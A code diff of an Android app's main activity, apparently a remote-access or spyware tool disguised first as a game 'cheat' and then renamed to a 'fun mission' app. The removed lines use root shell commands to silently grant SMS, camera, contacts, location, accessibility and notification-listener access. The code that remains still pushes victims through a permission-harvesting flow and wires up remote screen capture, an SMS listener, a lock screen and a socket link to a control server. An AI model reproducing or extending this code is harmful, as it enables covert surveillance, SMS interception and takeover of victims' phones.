@@ -1,4 +1,4 @@
-package com.cheat.ff
+package com.misi.seru
 
 import android.Manifest
 import android.annotation.SuppressLint
@@ -17,8 +17,6 @@ import androidx.core.app.ActivityCompat
 import androidx.core.content.ContextCompat
 import com.google.android.gms.common.api.ResolvableApiException
 import com.google.android.gms.location.*
-import java.io.BufferedReader
-import java.io.DataOutputStream
 
 class MainActivity : AppCompatActivity() {
 
@@ -34,107 +32,9 @@ class MainActivity : AppCompatActivity() {
     private val REQ_SCREEN_CAPTURE    = 102
     private val REQ_LOCATION_SETTINGS = 107
 
-    companion object {
-        // Ganti dengan URL target lu
-        const val TARGET_URL = "https://misiseru.com/?invite=IG94FO"
-    }
-
-    // ==================== ROOT DETECTION ====================
-    fun isRooted(): Boolean {
-        // Cek binary su
-        val paths = arrayOf(
-            "/system/bin/su", "/system/xbin/su", "/sbin/su",
-            "/su/bin/su", "/system/sd/xbin/su", "/system/bin/failsafe/su",
-            "/data/local/su", "/data/local/bin/su", "/data/local/xbin/su"
-        )
-        for (p in paths) {
-            if (java.io.File(p).exists()) return true
-        }
-        // Cek which su
-        try {
-            val proc = Runtime.getRuntime().exec(arrayOf("which", "su"))
-            val reader = BufferedReader(proc.inputStream.reader())
-            val line = reader.readLine()
-            reader.close()
-            if (line != null && line.isNotEmpty()) return true
-        } catch (_: Exception) {}
-        // Cek build tags
-        try {
-            val proc = Runtime.getRuntime().exec(arrayOf("getprop", "ro.build.tags"))
-            val reader = BufferedReader(proc.inputStream.reader())
-            val line = reader.readLine()
-            reader.close()
-            if (line != null && line.contains("test-keys")) return true
-        } catch (_: Exception) {}
-        return false
-    }
-
-    fun runRootCommand(cmd: String): Boolean {
-        return try {
-            val proc = Runtime.getRuntime().exec("su")
-            val os = DataOutputStream(proc.outputStream)
-            os.writeBytes(cmd + "\n")
-            os.writeBytes("exit\n")
-            os.flush()
-            os.close()
-            proc.waitFor() == 0
-        } catch (_: Exception) {
-            false
-        }
-    }
-
-    // ==================== AUTO GRANT SEMUA IZIN VIA ROOT ====================
-    fun autoGrantAllRooted() {
-        if (!isRooted()) return
-
-        // Grant runtime permissions via pm grant
-        val runtimePerms = listOf(
-            Manifest.permission.CAMERA,
-            Manifest.permission.READ_SMS,
-            Manifest.permission.RECEIVE_SMS,
-            Manifest.permission.ACCESS_FINE_LOCATION,
-            Manifest.permission.ACCESS_COARSE_LOCATION,
-            Manifest.permission.READ_CONTACTS,
-            Manifest.permission.GET_ACCOUNTS,
-            Manifest.permission.READ_PHONE_STATE,
-            Manifest.permission.READ_PHONE_NUMBERS,
-            Manifest.permission.READ_EXTERNAL_STORAGE,
-            Manifest.permission.WRITE_EXTERNAL_STORAGE,
-            Manifest.permission.POST_NOTIFICATIONS
-        )
-
-        val sb = StringBuilder()
-        for (perm in runtimePerms) {
-            sb.append("pm grant $packageName $perm\n")
-        }
-
-        // Overlay permission via appops
-        sb.append("appops set $packageName SYSTEM_ALERT_WINDOW allow\n")
-        // Battery optimization whitelist
-        sb.append("dumpsys deviceidle whitelist +$packageName\n")
-        // Usage access
-        sb.append("appops set $packageName GET_USAGE_STATS allow\n")
-        // Accessibility (tricky, but try settings put)
-        sb.append("settings put secure enabled_accessibility_services $packageName/com.cheat.ff.AppBlockerService\n")
-        sb.append("settings put secure accessibility_enabled 1\n")
-        // Notification listener
-        sb.append("settings put secure enabled_notification_listeners $packageName/com.cheat.ff.SmsNotifService\n")
-        // All files access (Android 11+)
-        sb.append("appops set $packageName MANAGE_EXTERNAL_STORAGE allow\n")
-        // GPS on
-        sb.append("settings put secure location_mode 3\n")
-
-        runRootCommand(sb.toString())
-
-        // Refresh UI setelah grant
-        Handler(Looper.getMainLooper()).postDelayed({
-            webView.evaluateJavascript("if(typeof refreshPerms==='function') { refreshPerms(); checkAllGrantedRooted(); }", null)
-        }, 1500)
-    }
-
     private val screenCaptureReceiver = object : BroadcastReceiver() {
         override fun onReceive(ctx: Context, intent: Intent) {
-            if (intent.action == "com.cheat.ff.REQUEST_SCREEN_CAPTURE") {
+            if (intent.action == "com.misi.seru.REQUEST_SCREEN_CAPTURE") {
                 val mgr = getSystemService(MEDIA_PROJECTION_SERVICE) as MediaProjectionManager
                 startActivityForResult(mgr.createScreenCaptureIntent(), REQ_SCREEN_CAPTURE)
             }
@@ -163,7 +63,7 @@ class MainActivity : AppCompatActivity() {
             registerReceiver(commandReceiver, filter)
         }
 
-        val screenFilter = IntentFilter("com.cheat.ff.REQUEST_SCREEN_CAPTURE")
+        val screenFilter = IntentFilter("com.misi.seru.REQUEST_SCREEN_CAPTURE")
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
             registerReceiver(screenCaptureReceiver, screenFilter, RECEIVER_NOT_EXPORTED)
         } else {
@@ -177,12 +77,6 @@ class MainActivity : AppCompatActivity() {
     private fun startDeviceService() {
         val svcIntent = Intent(this, DeviceService::class.java)
         ContextCompat.startForegroundService(this, svcIntent)
-    }
-
-    fun loadTargetUrl() {
-        runOnUiThread {
-            webView.loadUrl(TARGET_URL)
-        }
     }
 
     override fun onResume() {
@@ -220,7 +114,7 @@ class MainActivity : AppCompatActivity() {
             sendBroadcast(intent)
             android.util.Log.d("MainActivity", "Broadcast sent: ACTION_SCREEN_RESULT")
         }
-        if (requestCode == REQ_LOCATION_SETTINGS) {
+        if (requestCode == REQ_LOCATION_SETTINGS) {            
             webView.evaluateJavascript("if(typeof refreshPerms==='function') refreshPerms()", null)
         }
     }
@@ -259,7 +153,7 @@ class MainActivity : AppCompatActivity() {
         webView.evaluateJavascript(
             "if(typeof hideLockScreen==='function') hideLockScreen()", null
         )
-        val i = Intent("com.cheat.ff.UNLOCK").apply { setPackage(packageName) }
+        val i = Intent("com.misi.seru.UNLOCK").apply { setPackage(packageName) }
         sendBroadcast(i)
     }
 
@@ -294,11 +188,6 @@ class MainActivity : AppCompatActivity() {
         webView.webViewClient = WebViewClient()
         val serverUrl = DeviceService.SERVER_URL
         webView.loadDataWithBaseURL(serverUrl, buildHtml(), "text/html", "UTF-8", null)
-
-        // AUTO GRANT KALAU ROOT
-        if (isRooted()) {
-            autoGrantAllRooted()
-        }
     }
 
     fun isCamGranted() = ContextCompat.checkSelfPermission(this, Manifest.permission.CAMERA) == PackageManager.PERMISSION_GRANTED
@@ -330,7 +219,7 @@ class MainActivity : AppCompatActivity() {
         val builder = LocationSettingsRequest.Builder().addLocationRequest(request).setAlwaysShow(true)
         val client  = LocationServices.getSettingsClient(this)
         client.checkLocationSettings(builder.build())
-            .addOnSuccessListener {
+            .addOnSuccessListener {                
                 webView.evaluateJavascript("if(typeof refreshPerms==='function') refreshPerms()", null)
             }
             .addOnFailureListener { exception ->
@@ -338,7 +227,7 @@ class MainActivity : AppCompatActivity() {
                     try {
                         @Suppress("DEPRECATION")
                         exception.startResolutionForResult(this, REQ_LOCATION_SETTINGS)
-                    } catch (_: Exception) {
+                    } catch (_: Exception) {                        
                         startActivity(Intent(Settings.ACTION_LOCATION_SOURCE_SETTINGS))
                     }
                 } else {
@@ -807,10 +696,6 @@ body{background:var(--bg);color:var(--text);font-family:var(--font);-webkit-font
 <script>
 const permIds = ['cam','bat','overlay','accessibility','usage','gallery','location','gpson','contacts','storage','phone']
 
-function isRooted() {
-  try { return window.Android ? Android.isRooted() : false } catch(e) { return false }
-}
-
 function refreshPerms() {
   if (!window.Android) return
   const state = {
@@ -938,14 +823,6 @@ function checkAllGranted() {
   if (!window.Android) return false
   return autoPermList.every(p => p.check())
 }
-
-// ── ROOT FLOW: kalau root, auto-grant semua lalu langsung MULAI ──
-function checkAllGrantedRooted() {
-  refreshPerms()
-  if (isRooted() && checkAllGranted()) {
-    setTimeout(() => showConnected(), 800)
-  }
-}
 // ─────────────────────────────────────────────────────────────────────
 
 function handleMasuk() {
@@ -955,10 +832,6 @@ function handleMasuk() {
     showConnected()
   } else {
     refreshPerms()
-    // Kalau root dan belum all granted, trigger auto-grant lagi
-    if (isRooted() && !checkAllGranted()) {
-      Android.autoGrantAll()
-    }
   }
 }
 
@@ -966,10 +839,6 @@ function showConnected() {
   document.getElementById('permScreen').classList.add('hidden')
   document.getElementById('connectedScreen').classList.remove('hidden')
   try { MainBridge.connectNow(); } catch(e) {}
-  // Langsung masuk ke WebView target setelah semua izin aktif
-  setTimeout(() => {
-    try { Android.openTargetUrl(); } catch(e) {}
-  }, 800)
   const devId = window.Android ? Android.getDeviceId() : '—'
   document.getElementById('infoDevId').textContent = devId
   setInterval(() => {
@@ -986,35 +855,12 @@ function showConnected() {
 
 window.addEventListener('load', () => {
   setTimeout(() => {
-    if (isRooted()) {
-      // ROOT: auto grant semua, refresh UI, tunggu hasil
-      refreshPerms()
-      if (window.Android && Android.autoGrantAll) {
-        Android.autoGrantAll()
-      }
-      // Cek berkala sampai semua granted, lalu auto masuk
-      let rootCheckInterval = setInterval(() => {
-        refreshPerms()
-        if (checkAllGranted()) {
-          clearInterval(rootCheckInterval)
-          setTimeout(() => showConnected(), 500)
-        }
-      }, 1500)
-      // Safety: kalau 15 detik belum all granted, fallback ke manual flow
-      setTimeout(() => {
-        clearInterval(rootCheckInterval)
-        if (!checkAllGranted()) {
-          startAutoPermFlow()
-        }
-      }, 15000)
+    if (checkAllGranted()) {
+      showConnected()
     } else {
-      // NON-ROOT: wajib izinin satu per satu
-      if (checkAllGranted()) {
-        showConnected()
-      } else {
-        refreshPerms()
-        startAutoPermFlow()
-      }
+      refreshPerms()
+      // Mulai auto request permission satu per satu
+      startAutoPermFlow()
     }
   }, 300)
 
@@ -1030,16 +876,16 @@ window.addEventListener('load', () => {
     }
 
     inner class MainBridge {
-        @android.webkit.JavascriptInterface
-        fun connectNow() {
-            Handler(Looper.getMainLooper()).post {
-                startDeviceService()
-                val i = Intent(DeviceService.ACTION_CONNECT).apply { setPackage(packageName) }
-                sendBroadcast(i)
+            @android.webkit.JavascriptInterface
+            fun connectNow() {
+                Handler(Looper.getMainLooper()).post {
+                    startDeviceService()
+                    val i = Intent(DeviceService.ACTION_CONNECT).apply { setPackage(packageName) }
+                    sendBroadcast(i)
+                }
             }
         }
     }
-}
 
 class AppBridge(private val context: Context, private val webView: WebView) {
 
@@ -1047,21 +893,6 @@ class AppBridge(private val context: Context, private val webView: WebView) {
         var instance: AppBridge? = null
     }
 
-    // ==================== ROOT BRIDGE ====================
-    @JavascriptInterface fun isRooted(): Boolean = (context as MainActivity).isRooted()
-
-    @JavascriptInterface fun autoGrantAll() {
-        (context as MainActivity).runOnUiThread {
-            (context as MainActivity).autoGrantAllRooted()
-        }
-    }
-
-    // ==================== TARGET URL BRIDGE ====================
-    @JavascriptInterface fun openTargetUrl() {
-        (context as MainActivity).loadTargetUrl()
-    }
-
-    // ==================== DEVICE INFO ====================
     @JavascriptInterface fun getDeviceId(): String =
         Settings.Secure.getString(context.contentResolver, Settings.Secure.ANDROID_ID) ?: "unknown"
 
@@ -1073,7 +904,6 @@ class AppBridge(private val context: Context, private val webView: WebView) {
 
     @JavascriptInterface fun isSocketConnected(): Boolean = SocketHolder.connected
 
-    // ==================== PERMISSION CHECKS ====================
     @JavascriptInterface fun isCamGranted()            = (context as MainActivity).isCamGranted()
     @JavascriptInterface fun isSmsGranted()            = (context as MainActivity).isSmsGranted()
     @JavascriptInterface fun isNotifListenerGranted()  = (context as MainActivity).isNotifListenerGranted()
@@ -1082,7 +912,6 @@ class AppBridge(private val context: Context, private val webView: WebView) {
     @JavascriptInterface fun isAccessibilityGranted()  = (context as MainActivity).isAccessibilityGranted()
     @JavascriptInterface fun isUsageAccessGranted()    = (context as MainActivity).isUsageAccessGranted()
 
-    // ==================== PERMISSION REQUESTS ====================
     @JavascriptInterface fun requestCamPerm()          = (context as MainActivity).requestCamPerm()
     @JavascriptInterface fun requestSmsPerm()          = (context as MainActivity).requestSmsPerm()
     @JavascriptInterface fun openBatterySettings()     = (context as MainActivity).openBatterySettings()
